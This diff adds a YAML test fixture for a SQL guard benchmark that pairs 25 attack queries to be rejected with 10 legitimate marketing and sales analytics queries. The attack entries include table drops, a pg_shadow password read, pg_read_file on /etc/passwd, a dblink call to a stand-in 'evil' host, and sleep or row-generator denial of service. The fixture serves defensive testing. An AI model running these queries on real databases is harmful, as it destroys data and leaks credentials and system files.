@@ -1,0 +1,78 @@
+# RAG-SQL guard bench ($0): every `attack` must be rejected, every `legit` must pass.
+# Run: python eval/rag_sql_guard/run.py   (compares the old regex guard with src/agents/rag_sql_guard.py)
+attack:
+  - {id: A01, domain: marketing, why: multi statement, sql: "SELECT campaign_id FROM campaigns LIMIT 10; DROP TABLE campaigns"}
+  - {id: A02, domain: marketing, why: DML, sql: "DELETE FROM campaigns"}
+  - {id: A03, domain: marketing, why: data-modifying CTE, sql: "WITH d AS (DELETE FROM campaigns RETURNING campaign_id) SELECT campaign_id FROM d LIMIT 10"}
+  - {id: A04, domain: marketing, why: SELECT INTO creates a table, sql: "SELECT campaign_id INTO backup FROM campaigns LIMIT 10"}
+  - {id: A05, domain: marketing, why: row locks, sql: "SELECT campaign_id FROM campaigns LIMIT 10 FOR UPDATE"}
+  - {id: A06, domain: marketing, why: DoS sleep, sql: "SELECT pg_sleep(30) FROM campaigns LIMIT 1"}
+  - {id: A07, domain: marketing, why: system catalog, sql: "SELECT usename, passwd FROM pg_catalog.pg_shadow LIMIT 10"}
+  - {id: A08, domain: marketing, why: information_schema, sql: "SELECT table_name FROM information_schema.tables LIMIT 10"}
+  - {id: A09, domain: marketing, why: other domain's table, sql: "SELECT order_id FROM orders LIMIT 10"}
+  - {id: A10, domain: sales, why: other domain's table, sql: "SELECT spend FROM ad_spend LIMIT 10"}
+  - {id: A11, domain: marketing, why: column not in schema (PII probe), sql: "SELECT campaign_id, customer_email FROM campaigns LIMIT 10"}
+  - {id: A12, domain: marketing, why: no LIMIT, sql: "SELECT campaign_id FROM campaigns"}
+  - {id: A13, domain: marketing, why: LIMIT too large, sql: "SELECT campaign_id FROM campaigns LIMIT 1000000"}
+  - {id: A14, domain: marketing, why: LIMIT from a parameter, sql: "SELECT campaign_id FROM campaigns LIMIT :n"}
+  - {id: A15, domain: marketing, why: file read, sql: "SELECT pg_read_file('/etc/passwd') FROM campaigns LIMIT 1"}
+  - {id: A16, domain: marketing, why: server settings leak, sql: "SELECT current_setting('server_version') FROM campaigns LIMIT 1"}
+  - {id: A17, domain: marketing, why: dblink exfiltration, sql: "SELECT a FROM dblink('host=evil', 'select 1') AS t(a int) LIMIT 1"}
+  - {id: A18, domain: marketing, why: set_config, sql: "SELECT set_config('statement_timeout', '0', false) FROM campaigns LIMIT 1"}
+  - {id: A19, domain: marketing, why: UNION into a system table, sql: "SELECT campaign_id FROM campaigns UNION SELECT usename FROM pg_user LIMIT 10"}
+  - {id: A20, domain: marketing, why: comment then second statement, sql: "/* report */ select campaign_id from campaigns limit 5; drop table ad_spend"}
+  - {id: A21, domain: marketing, why: not parseable, sql: "SELECT FROM WHERE"}
+  - {id: A22, domain: marketing, why: row generator DoS, sql: "SELECT g FROM generate_series(1, 1000000000) AS g LIMIT 10"}
+  - {id: A23, domain: marketing, why: other schema, sql: "SELECT campaign_id FROM archive.campaigns LIMIT 10"}
+  - {id: A24, domain: marketing, why: subquery into system catalog, sql: "SELECT campaign_id FROM campaigns WHERE channel IN (SELECT rolname FROM pg_roles) LIMIT 10"}
+  - {id: A25, domain: marketing, why: version leak, sql: "SELECT version() FROM campaigns LIMIT 1"}
+legit:
+  - id: L01
+    domain: marketing
+    why: golden mkt_spend_by_campaign + LIMIT
+    sql: |
+      SELECT
+          CASE WHEN :grain = 'week'
+              THEN to_char(s.spend_date, 'IYYY-"W"IW')
+              ELSE to_char(s.spend_date, 'YYYY-MM') END AS period,
+          s.campaign_id, c.campaign_name, c.channel,
+          SUM(s.spend) AS ad_spend, SUM(s.attributed_revenue) AS attributed_revenue
+      FROM ad_spend AS s
+      JOIN campaigns AS c ON c.campaign_id = s.campaign_id
+      WHERE s.spend_date >= :period_start AND s.spend_date < :period_end
+        AND (CAST(:channels AS text[]) IS NULL OR c.channel = ANY(CAST(:channels AS text[])))
+        AND (CAST(:exclude_channels AS text[]) IS NULL OR c.channel <> ALL(CAST(:exclude_channels AS text[])))
+      GROUP BY 1, 2, 3, 4
+      ORDER BY 1, 2
+      LIMIT 1000
+  - id: L02
+    domain: sales
+    why: golden sales_net_sales_by_campaign_linear + LIMIT
+    sql: |
+      SELECT
+          to_char(o.order_date, 'YYYY-MM') AS period, a.campaign_id,
+          SUM((o.gross_amount - o.discount_amount - COALESCE(r.refund_30d, 0)) * a.credit_weight) AS reconciled_revenue
+      FROM orders AS o
+      JOIN order_attribution AS a ON a.order_id = o.order_id
+      LEFT JOIN (
+          SELECT rf.order_id, SUM(rf.refund_amount) AS refund_30d
+          FROM refunds AS rf
+          JOIN orders AS original_order ON original_order.order_id = rf.order_id
+          WHERE rf.refunded_at >= original_order.order_date
+            AND rf.refunded_at < original_order.order_date + INTERVAL '30 days'
+            AND rf.refunded_at <= :as_of_date
+          GROUP BY rf.order_id
+      ) AS r ON r.order_id = o.order_id
+      WHERE o.order_status = 'completed'
+        AND o.order_date >= :period_start AND o.order_date < :period_end
+      GROUP BY 1, 2
+      ORDER BY 1, 2
+      LIMIT 1000
+  - {id: L03, domain: marketing, why: golden coverage + LIMIT, sql: "SELECT to_char(spend_date, 'YYYY-MM') AS period, MIN(spend_date) AS first_date, MAX(spend_date) AS last_date, COUNT(*) AS source_row_count, COUNT(DISTINCT campaign_id) AS campaign_count FROM ad_spend GROUP BY 1 ORDER BY 1 LIMIT 100"}
+  - {id: L04, domain: sales, why: golden check_linear_attribution + LIMIT, sql: "SELECT order_id FROM order_attribution GROUP BY order_id HAVING ABS(SUM(credit_weight) - 1) > 0.000001 OR MAX(credit_weight) - MIN(credit_weight) > 0.000001 ORDER BY order_id LIMIT 1000"}
+  - {id: L05, domain: marketing, why: CTE + window top campaign per channel, sql: "WITH spend AS (SELECT c.channel, s.campaign_id, SUM(s.spend) AS total FROM ad_spend AS s JOIN campaigns AS c ON c.campaign_id = s.campaign_id WHERE s.spend_date >= :period_start AND s.spend_date < :period_end GROUP BY 1, 2), ranked AS (SELECT channel, campaign_id, total, ROW_NUMBER() OVER (PARTITION BY channel ORDER BY total DESC) AS rn FROM spend) SELECT channel, campaign_id, total FROM ranked WHERE rn = 1 ORDER BY total DESC LIMIT 50"}
+  - {id: L06, domain: marketing, why: public schema + ratio with NULLIF, sql: "SELECT c.channel, ROUND(SUM(s.attributed_revenue) / NULLIF(SUM(s.spend), 0), 2) AS roas FROM public.ad_spend AS s JOIN public.campaigns AS c ON c.campaign_id = s.campaign_id GROUP BY c.channel ORDER BY roas DESC LIMIT 10"}
+  - {id: L07, domain: sales, why: month-over-month with LAG + date_trunc, sql: "SELECT date_trunc('month', order_date) AS month, SUM(gross_amount - discount_amount) AS net, LAG(SUM(gross_amount - discount_amount)) OVER (ORDER BY date_trunc('month', order_date)) AS prev_net FROM orders WHERE order_status = 'completed' GROUP BY 1 ORDER BY 1 LIMIT 24"}
+  - {id: L08, domain: sales, why: refund rate with EXTRACT + AVG, sql: "SELECT EXTRACT(month FROM refunded_at) AS m, COUNT(*) AS refunds, AVG(refund_amount) AS avg_refund FROM refunds WHERE refunded_at >= :period_start GROUP BY 1 ORDER BY 1 LIMIT 12"}
+  - {id: L09, domain: marketing, why: trailing semicolon, sql: "SELECT channel, COUNT(DISTINCT campaign_id) AS n FROM campaigns GROUP BY channel ORDER BY n DESC LIMIT 20;"}
+  - {id: L10, domain: marketing, why: lower-case keywords + CASE bucket, sql: "select campaign_id, case when sum(spend) > :threshold then 'high' else 'low' end as bucket from ad_spend group by campaign_id order by campaign_id limit 500"}
